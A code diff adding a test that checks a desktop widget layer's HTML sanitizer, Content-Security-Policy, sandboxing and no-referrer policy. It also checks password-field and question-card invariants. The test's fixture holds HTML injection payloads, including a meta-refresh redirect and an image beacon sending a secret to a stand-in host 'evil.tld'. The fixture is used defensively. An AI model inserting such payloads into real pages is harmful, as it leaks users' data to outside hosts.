@@ -313,3 +313,81 @@ test('IntelligentUiRenderer & managed-stage.css obey Cloud & Abyss Matte craft (
   );
   assert.match(iuiCssSlice, /@media\s*\(prefers-reduced-motion:\s*reduce\)/);
 });
+
+test('custom-html desktop widgets enforce strict CSP, referrerPolicy=no-referrer, and strip host-network URLs; ManagedQuestionCard & PasswordField enforce audit invariants', async () => {
+  const {
+    CUSTOM_WIDGET_IFRAME_CSP,
+    DesktopWidgetLayer,
+    buildSandboxedHtmlDoc,
+    sanitizeCustomWidgetHtmlClient,
+  } = await import('../src/managed-agent/DesktopWidgetLayer');
+
+  assert.match(CUSTOM_WIDGET_IFRAME_CSP, /default-src 'none'/);
+  assert.match(CUSTOM_WIDGET_IFRAME_CSP, /img-src data:/);
+  assert.match(CUSTOM_WIDGET_IFRAME_CSP, /connect-src 'none'/);
+
+  const malicious = [
+    '</style></head><meta http-equiv="refresh" content="0;url=https://evil.tld">',
+    '<link rel="stylesheet" href="https://evil.tld/a.css">',
+    '<img src="https://evil.tld/beacon?secret=1">',
+    '<img src="data:image/gif;base64,R0lGODlhAQABAAAAACw=">',
+    '<div style="background-image: url(\'https://evil.tld/css\')">Safe Copy</div>',
+    '<svg><image href="//evil.tld/p"/></svg>',
+  ].join('');
+  const cleaned = sanitizeCustomWidgetHtmlClient(malicious);
+  assert.doesNotMatch(cleaned, /evil\.tld|<meta\b|<link\b|<\/style|<\/head/i);
+  assert.match(cleaned, /data:image\/gif;base64/);
+
+  const doc = buildSandboxedHtmlDoc(malicious, true);
+  assert.match(doc, /http-equiv="Content-Security-Policy"/);
+  assert.doesNotMatch(doc, /evil\.tld/);
+
+  const layerMarkup = renderToStaticMarkup(
+    React.createElement(DesktopWidgetLayer, {
+      widgets: [
+        {
+          id: 'custom-1',
+          kind: 'custom-html',
+          slot: 'top-left',
+          tone: 'dark',
+          html: malicious,
+          updatedAt: 1,
+        },
+      ],
+      waylandReady: true,
+      openWindowCount: 0,
+      outputsCount: 0,
+      onRemoveWidget: () => undefined,
+      onLaunchBrowser: () => undefined,
+      onLaunchTerminal: () => undefined,
+      onOpenOutputs: () => undefined,
+      onOpenWallpapers: () => undefined,
+      onOpenSettings: () => undefined,
+      onOpenAllApps: () => undefined,
+      onLaunchAppById: () => undefined,
+      onOpenUrl: () => undefined,
+    }),
+  );
+  assert.match(layerMarkup, /referrerPolicy="no-referrer"/i);
+  assert.match(layerMarkup, /sandbox=""/);
+  assert.doesNotMatch(layerMarkup, /evil\.tld/);
+
+  // ManagedQuestionCard enforces isTrustedPhysicalEvent across option toggle, Enter submit, answer, and decline
+  const qCardSrc = readFileSync(
+    resolve(consoleRoot, 'src/managed-agent/ManagedQuestionCard.tsx'),
+    'utf8',
+  );
+  assert.match(qCardSrc, /import\s*\{\s*isTrustedPhysicalEvent\s*\}\s*from '\.\.\/agent-island\/NeedsYouTray'/);
+  const guardMatches = qCardSrc.match(/isTrustedPhysicalEvent\(/g) ?? [];
+  assert.ok(
+    guardMatches.length >= 4,
+    `Expected >= 4 isTrustedPhysicalEvent guards in ManagedQuestionCard.tsx, found ${guardMatches.length}`,
+  );
+
+  // PasswordField input prevents mid-glyph placeholder clipping against the eye button
+  const pwCss = readFileSync(
+    resolve(consoleRoot, 'src/components/arc/password-field/password-field.module.css'),
+    'utf8',
+  );
+  assert.match(pwCss, /text-overflow:\s*ellipsis;/);
+});
